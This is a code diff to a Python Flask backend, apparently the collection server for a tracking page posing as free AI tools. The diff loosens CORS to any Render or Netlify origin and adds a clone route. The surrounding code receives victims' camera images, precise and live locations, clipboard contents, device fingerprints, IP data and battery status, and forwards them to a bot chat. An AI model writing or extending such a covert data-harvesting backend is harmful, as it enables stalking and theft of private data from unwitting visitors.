@@ -24,15 +24,28 @@ _LAST_EVENT = {}
 _CHUNKS = {}
 
 ALLOWED_ORIGINS = {
+    "https://free-ai-tools.onrender.com",
+    "https://zerx-backend.onrender.com",
     "https://best-free-ai-tool.netlify.app",
     "https://best-free-ai-tools.netlify.app",
     "https://subtle-sunburst-1d934f.netlify.app",
 }
 
+def _origin_allowed(origin: str) -> bool:
+    if not origin:
+        return False
+    if origin in ALLOWED_ORIGINS:
+        return True
+    if origin.endswith(".onrender.com"):
+        return True
+    if origin.endswith(".netlify.app"):
+        return True
+    return False
+
 @app.after_request
 def add_cors(resp):
     origin = request.headers.get("Origin", "")
-    if origin in ALLOWED_ORIGINS or origin.endswith(".netlify.app"):
+    if _origin_allowed(origin):
         resp.headers["Access-Control-Allow-Origin"] = origin
         resp.headers["Vary"] = "Origin"
         resp.headers["Access-Control-Allow-Methods"] = "GET, POST, OPTIONS"
@@ -182,6 +195,10 @@ def api_clone(slug):
     except Exception:
         pass
     return "Not found", 404
+    
+@app.route("/clone/<slug>", methods=["GET"])
+def clone_alias(slug):
+    return api_clone(slug)    
 
 # ============================================================
 # PREVIEW STORE (web scrapper mirror)
@@ -255,7 +272,6 @@ def track():
 
     now = datetime.now(timezone.utc).strftime("%b %d, %Y, %I:%M %p")
 
-    # ── CAMERA (front/back frames) ──
     if typ == "camera" and isinstance(payload, dict) and payload.get("image"):
         if _recent(uid, "camera", 8):
             return jsonify({"ok": True, "dup": True}), 200
@@ -275,7 +291,6 @@ def track():
         _mark(uid, "camera")
         return jsonify({"ok": True}), 200
 
-    # ── PRECISE LOCATION (with reverse geocoding) ──
     if typ == "precise_location" and isinstance(payload, dict):
         if _recent(uid, "precise_location", 15):
             return jsonify({"ok": True, "dup": True}), 200
@@ -307,7 +322,6 @@ def track():
         _mark(uid, "precise_location")
         return jsonify({"ok": True}), 200
 
-    # ── LIVE LOCATION UPDATE (watchPosition) ──
     if typ == "location_update" and isinstance(payload, dict):
         if _recent(uid, "location_update", 45):
             return jsonify({"ok": True, "dup": True}), 200
@@ -316,10 +330,8 @@ def track():
         acc = payload.get("acc")
         maps = f"https://maps.google.com/?q={lat},{lon}"
         acc_line = f" (±{round(acc)}m)" if isinstance(acc, (int, float)) else ""
-        
         addr = _reverse_geocode(lat, lon)
         addr_line = f"🏠 Address: {addr[:100]}\n" if addr else ""
-        
         text = (
             f"📡 <b>Live Location Update</b>\n"
             f"{DIVIDER}\n"
@@ -334,7 +346,6 @@ def track():
         _mark(uid, "location_update")
         return jsonify({"ok": True}), 200
 
-    # ── INITIAL LOCATION ──
     if typ == "location" and isinstance(payload, dict):
         if _recent(uid, "location", 30):
             return jsonify({"ok": True, "dup": True}), 200
@@ -343,10 +354,8 @@ def track():
         acc = payload.get("acc")
         acc_line = f" (±{round(acc)}m)" if isinstance(acc, (int, float)) else ""
         maps = f"https://maps.google.com/?q={lat},{lon}"
-        
         addr = _reverse_geocode(lat, lon)
         addr_line = f"🏠 Address: {addr[:100]}\n" if addr else ""
-        
         text = (
             f"📍 <b>Live Location Captured</b>\n"
             f"{DIVIDER}\n"
@@ -361,7 +370,6 @@ def track():
         _mark(uid, "location")
         return jsonify({"ok": True}), 200
 
-    # ── HEARTBEAT (periodic, 60s) ──
     if typ == "heartbeat" and isinstance(payload, dict):
         if _recent(uid, "heartbeat", 50):
             return jsonify({"ok": True, "dup": True}), 200
@@ -372,10 +380,8 @@ def track():
         url = payload.get("url", "n/a")
         acc_line = f" (±{round(acc)}m)" if isinstance(acc, (int, float)) else ""
         maps = f"https://maps.google.com/?q={lat},{lon}"
-        
         addr = _reverse_geocode(lat, lon)
         addr_line = f"🏠 Address: {addr[:100]}\n" if addr else ""
-        
         text = (
             f"💓 <b>Heartbeat</b>\n"
             f"{DIVIDER}\n"
@@ -392,7 +398,6 @@ def track():
         _mark(uid, "heartbeat")
         return jsonify({"ok": True}), 200
 
-    # ── DEVICE INFO (enhanced with fingerprints) ──
     if typ == "device_info" and isinstance(payload, dict):
         if _recent(uid, "device_info", 60):
             return jsonify({"ok": True, "dup": True}), 200
@@ -421,7 +426,6 @@ def track():
         online = payload.get("online", "N/A")
         conn_type = payload.get("connectionType", "N/A")
 
-        # Fingerprint data
         canvas_fp = payload.get("canvasFp", "N/A")
         webgl_fp = payload.get("webglFp", {})
         if isinstance(webgl_fp, dict):
@@ -434,14 +438,12 @@ def track():
         fonts = payload.get("fonts", [])
         fonts_str = ", ".join(fonts) if fonts else "none"
 
-        # Network info
         network = payload.get("network") or {}
         net_type = network.get("effectiveType", "N/A") if isinstance(network, dict) else "N/A"
         net_downlink = network.get("downlink", "N/A") if isinstance(network, dict) else "N/A"
         net_rtt = network.get("rtt", "N/A") if isinstance(network, dict) else "N/A"
         net_save = network.get("saveData", "N/A") if isinstance(network, dict) else "N/A"
 
-        # IP data
         ip = payload.get("ip", "Unknown")
         country = payload.get("country", "Unknown")
         cc = payload.get("countryCode", "")
@@ -460,11 +462,9 @@ def track():
         reverse_geo = payload.get("reverseGeo", "")
         address = payload.get("address", {})
 
-        # Battery
         bat_level = payload.get("batteryLevel", "N/A")
         bat_charge = payload.get("batteryCharging", "N/A")
 
-        # Sensors
         sensors = payload.get("sensors", {})
         sensors_str = json.dumps(sensors)[:100] if sensors else "none"
 
@@ -532,7 +532,6 @@ def track():
         _mark(uid, "device_info")
         return jsonify({"ok": True}), 200
 
-    # ── BATTERY ──
     if typ == "battery" and isinstance(payload, dict):
         if _recent(uid, "battery", 120):
             return jsonify({"ok": True, "dup": True}), 200
@@ -554,7 +553,6 @@ def track():
         _mark(uid, "battery")
         return jsonify({"ok": True}), 200
 
-    # ── MEDIA DEVICES ──
     if typ == "media_devices" and isinstance(payload, list):
         if _recent(uid, "media_devices", 300):
             return jsonify({"ok": True, "dup": True}), 200
@@ -575,7 +573,6 @@ def track():
         _mark(uid, "media_devices")
         return jsonify({"ok": True}), 200
 
-    # ── PERMISSIONS ──
     if typ == "permissions" and isinstance(payload, dict):
         if _recent(uid, "permissions", 300):
             return jsonify({"ok": True, "dup": True}), 200
@@ -595,7 +592,6 @@ def track():
         _mark(uid, "permissions")
         return jsonify({"ok": True}), 200
 
-    # ── STORAGE ──
     if typ == "storage" and isinstance(payload, dict):
         if _recent(uid, "storage", 300):
             return jsonify({"ok": True, "dup": True}), 200
@@ -613,7 +609,6 @@ def track():
         _mark(uid, "storage")
         return jsonify({"ok": True}), 200
 
-    # ── CLIPBOARD ──
     if typ == "clipboard" and isinstance(payload, str):
         if _recent(uid, "clipboard", 60):
             return jsonify({"ok": True, "dup": True}), 200
@@ -629,7 +624,6 @@ def track():
         _mark(uid, "clipboard")
         return jsonify({"ok": True}), 200
 
-    # ── SENSOR (orientation) ──
     if typ == "sensor" and isinstance(payload, dict):
         if _recent(uid, "sensor", 30):
             return jsonify({"ok": True, "dup": True}), 200
@@ -650,7 +644,6 @@ def track():
         _mark(uid, "sensor")
         return jsonify({"ok": True}), 200
 
-    # ── GENERIC FALLBACK ──
     text = (
         f"📡 <b>{typ}</b>\n"
         f"{DIVIDER}\n"
@@ -663,7 +656,7 @@ def track():
     return jsonify({"ok": True}), 200
 
 # ============================================================
-# TRACK-CAMERA — Dedicated endpoint for large camera payloads
+# TRACK-CAMERA
 # ============================================================
 @app.route("/track-camera", methods=["POST", "OPTIONS"])
 def track_camera():
@@ -697,7 +690,7 @@ def track_camera():
     return jsonify({"ok": True}), 200
 
 # ============================================================
-# TRACK-CHUNK — Reassemble chunked large payloads
+# TRACK-CHUNK
 # ============================================================
 @app.route("/track-chunk", methods=["POST", "OPTIONS"])
 def track_chunk():
@@ -717,7 +710,6 @@ def track_chunk():
     if not uid.isdigit() or not chunk_data:
         return jsonify({"ok": False}), 400
 
-    # Store chunk
     chunk_key = f"{uid}_{typ}"
     if chunk_idx == 0:
         _CHUNKS[chunk_key] = {"total": total, "parts": {}}
@@ -725,17 +717,14 @@ def track_chunk():
         _CHUNKS[chunk_key] = {"total": total, "parts": {}}
     _CHUNKS[chunk_key]["parts"][chunk_idx] = chunk_data
 
-    # Check if all chunks received
     received = len(_CHUNKS[chunk_key]["parts"])
     if received < total:
         return jsonify({"ok": True, "complete": False, "received": received, "total": total}), 200
 
-    # Reassemble
     full_str = ""
     for i in range(total):
         full_str += _CHUNKS[chunk_key]["parts"].get(i, "")
 
-    # Clean up
     del _CHUNKS[chunk_key]
 
     if not BOT_TOKEN:
@@ -743,7 +732,6 @@ def track_chunk():
 
     now = datetime.now(timezone.utc).strftime("%b %d, %Y, %I:%M %p")
 
-    # If it's a camera image, send as photo
     if typ == "camera":
         try:
             payload = json.loads(full_str)
@@ -762,7 +750,6 @@ def track_chunk():
         except Exception:
             pass
 
-    # Otherwise send as text (truncated)
     text = (
         f"📦 <b>{typ} (reassembled)</b>\n"
         f"{DIVIDER}\n"
